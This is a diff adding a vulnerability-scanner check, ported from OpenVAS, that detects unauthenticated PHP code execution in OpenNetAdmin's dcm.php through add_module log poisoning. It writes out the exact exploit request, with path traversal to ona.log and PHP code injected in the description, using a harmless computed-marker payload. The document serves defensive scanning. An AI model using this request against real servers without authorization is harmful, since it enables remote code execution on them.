@@ -1,0 +1,124 @@
+# OpenNetAdmin — PHP code execution through the add_module log poisoning (dcm.php)
+#
+# dcm.php of OpenNetAdmin (up to 13.03.01) lets an unauthenticated visitor run the add_module command with the
+# module "file" option pointing at the application log (../../../../var/log/ona.log). The description option is
+# written to that log, and loading the module afterwards includes the log as PHP, so code placed in the
+# description runs on the server.
+#
+# Detection (QoD 97, benign, intrusive: writes one line to the application log):
+#   1. GET <dir>/ must show <title>OpenNetAdmin :: (fingerprint), in /ona and the web root.
+#   2. POST <dir>/dcm.php (add_module) with a random module name and a description holding
+#        <?php echo 'NOCTIS'.(A*B) ?>
+#      (two random numbers); the reply must say "Module ADDED".
+#   3. GET <dir>/dcm.php?module=<name> must return NOCTIS followed by the product, which only the server running
+#      the logged code can compute.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_opennetadmin_61004.nasl (GPL-2.0-only).
+# Differences from the NASL: the logged code prints a computed marker instead of a plain string, and the marker
+# must be the computed product (a page that only reflects the description cannot produce it).
+uid: c41b7e60-9d25-4a8f-83e1-6f0a2d95b7c3
+name: "OpenNetAdmin dcm.php add_module log poisoning PHP code execution"
+description: |
+  dcm.php of OpenNetAdmin lets an unauthenticated visitor add a module whose file is the application log and
+  whose description is written to that log; loading the module then runs the PHP in the log.
+
+  This check looks for the OpenNetAdmin page title in /ona and the web root, adds a module under a random name
+  with a description that prints a marker followed by the product of two random numbers, and loads it. The issue
+  is reported when the reply contains that product, which only the server executing the logged code can
+  produce. The payload runs no command; it leaves one line in the OpenNetAdmin log.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [opennetadmin, ona, php, code-injection, log-poisoning, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2013/gb_opennetadmin_61004.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/61004"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b), mod: "noctis" + rand_hex(6) }
+
+  - id: init-fp
+    action: set_var
+    var_name: fp
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/ona", ""]
+
+  - id: init-add
+    action: set_var
+    var_name: add
+    var_value: {status: 0, body: ""}
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: home
+    action: http_request
+    method: GET
+    path: "{{dir}}/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: fp
+
+  - id: gate-check
+    action: script
+    store_as: gate
+    code: 'fp.status == 200 && type_of(fp.body) == "string" && stridx(fp.body, "<title>OpenNetAdmin ::") >= 0'
+
+  - id: add-module
+    action: http_request
+    method: POST
+    path: "{{dir}}/dcm.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Content-Type: application/x-www-form-urlencoded
+    body: "options%5Bdesc%5D=%3C%3Fphp+echo+%27NOCTIS%27.%28{{sc.a}}*{{sc.b}}%29+%3F%3E&module=add_module&options%5Bname%5D={{sc.mod}}&options%5Bfile%5D=..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fvar%2Flog%2Fona.log"
+    condition: "gate"
+    store_as: add
+
+  - id: load-module
+    action: http_request
+    method: GET
+    path: "{{dir}}/dcm.php?module={{sc.mod}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: 'gate && add.status > 0 && type_of(add.body) == "string" && stridx(add.body, "Module ADDED") >= 0'
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: gate && run.status > 0 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "OpenNetAdmin dcm.php add_module log poisoning PHP code execution"
+        description: "OpenNetAdmin accepted a module whose file is its own log and whose description holds PHP code, and loading the module executed that code: the reply contains the product of two random numbers that only the server running the logged code can compute. Anyone who can reach OpenNetAdmin can run PHP code on the server."
+        remediation: "Upgrade OpenNetAdmin to a release that fixes dcm.php, and do not expose it to untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/dcm.php (add_module) then GET {{dir}}/dcm.php?module={{sc.mod}} returned the computed marker {{sc.want}}"
+      stop: true
